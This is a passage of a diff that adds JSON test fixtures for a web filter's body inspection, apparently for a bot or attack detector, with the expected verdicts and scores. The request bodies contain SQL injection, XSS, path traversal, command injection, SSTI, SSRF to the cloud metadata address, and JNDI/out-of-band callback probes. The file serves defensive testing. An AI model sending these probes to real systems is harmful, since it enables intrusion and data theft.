+      "body": "------b7\r\nContent-Disposition: form-data; name=\"id\"\r\n\r\n1' OR '1'='1\r\n------b7\r\nContent-Disposition: form-data; name=\"more\"\r\n\r\nxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_a_field_name_and_a_json_key_are_read_too#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "%3Cscript%3Ealert(1)%3C/script%3E=1"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=<script>alert(1)</script>",
+       "body:xss"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_a_field_name_and_a_json_key_are_read_too#2",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"{{7*7}}\": 1}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field={{7*7}}",
+       "body:ssti"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_a_request_a_page_forced_is_refused_not_scored#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Sec-Fetch-Site": "cross-site",
+       "Sec-Fetch-Mode": "navigate",
+       "Sec-Fetch-Dest": "document",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=1%27+OR+%271%27%3D%271"
+     },
+     "expect": {
+      "action": "refuse",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 0
+     }
+    },
+    {
+     "at": 1,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=5"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_body#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "name=Sam&id=1%27+OR+%271%27%3D%271"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_body#2",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"name\": \"Sam\", \"id\": \"1' OR '1'='1\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_body#3",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/vnd.api+json; charset=utf-8"
+      },
+      "body": "{\"q\": [{\"x\": 1, \"id\": \"1' OR '1'='1\"}]}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_body#4",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\nSam\r\n------b7\r\nContent-Disposition: form-data; name=\"id\"\r\n\r\n1' OR '1'='1\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=1%27+OR+%271%27%3D%271"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#2",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"1' OR '1'='1\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#3",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=%3Cscript%3Ealert%281%29%3C%2Fscript%3E"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:xss"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#4",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"<script>alert(1)</script>\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:xss"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#5",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=..%2F..%2F..%2F..%2Fetc%2Fpasswd"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:traversal"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#6",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"../../../../etc/passwd\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:traversal"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#7",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=127.0.0.1%3B+cat+%2Fetc%2Fhosts"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:cmdi",
+       "body:field=id"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#8",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"127.0.0.1; cat /etc/hosts\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:cmdi",
+       "body:field=id"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#9",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=%7B%7B7%2A7%7D%7D"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:ssti"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#10",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"{{7*7}}\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:ssti"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#11",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=http%3A%2F%2F169.254.169.254%2Flatest%2F"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:ssrf-metadata"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#12",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"http://169.254.169.254/latest/\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:ssrf-metadata"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#13",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=%24%7Bjndi%3Aldap%3A%2F%2Fx.example%2Fa%7D"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:jndi"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#14",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"${jndi:ldap://x.example/a}\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:jndi"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#15",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=http%3A%2F%2Fa1b2.oast.fun%2F"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:oob-callback"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_each_kind_of_payload#16",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"id\": \"http://a1b2.oast.fun/\"}"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:oob-callback"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_off_by_default#1",
+   "config": {
+    "mode": "enforce"
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "id=1%27+OR+%271%27%3D%271"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_one_body_throttles_and_never_blocks_on_its_own#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "a=1%27+OR+%271%27%3D%271&b=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&c=..%2F..%2F..%2F..%2Fetc%2Fpasswd&d=%7B%7B7%2A7%7D%7D"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=a",
+       "body:sqli",
+       "body:ssti",
+       "body:traversal",
+       "body:xss"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    },
+    {
+     "at": 1,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "a=1%27+OR+%271%27%3D%271"
+     },
+     "expect": {
+      "action": "block",
+      "hits": [
+       "behavior:ignored-retry-after",
+       "body:field=a",
+       "body:sqli"
+      ],
+      "score": 104.942271087
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_only_the_first_inspect_body_limit_bytes#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true,
+    "inspect_body_limit": 300
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "pad=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx&id=1%27+OR+%271%27%3D%271"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=id",
+       "body:sqli"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_only_the_first_inspect_body_limit_bytes#2",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true,
+    "inspect_body_limit": 200
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "pad=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx&id=1%27+OR+%271%27%3D%271"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_the_field_is_printable_and_short_in_the_event#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "café \n\u001b[31m=%7B%7B7*7%7D%7D"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=caf....[31m",
+       "body:ssti"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "Payloads/test_the_field_is_printable_and_short_in_the_event#2",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "nnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnn=%7B%7B7*7%7D%7D"
+     },
+     "expect": {
+      "action": "throttle",
+      "hits": [
+       "body:field=nnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnnn",
+       "body:ssti"
+      ],
+      "score": 50,
+      "retry_after": 120
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_app_traffic_passes#1",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"query\": \"query Item($id: ID!) { item(id: $id) { name price(currency: \\\"EUR\\\") } }\", \"variables\": {\"id\": \"5\"}}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_app_traffic_passes#2",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"filter\": \"status = 'open' and owner = 'sam'\", \"sort\": [\"-id\", \"name\"]}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_app_traffic_passes#3",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
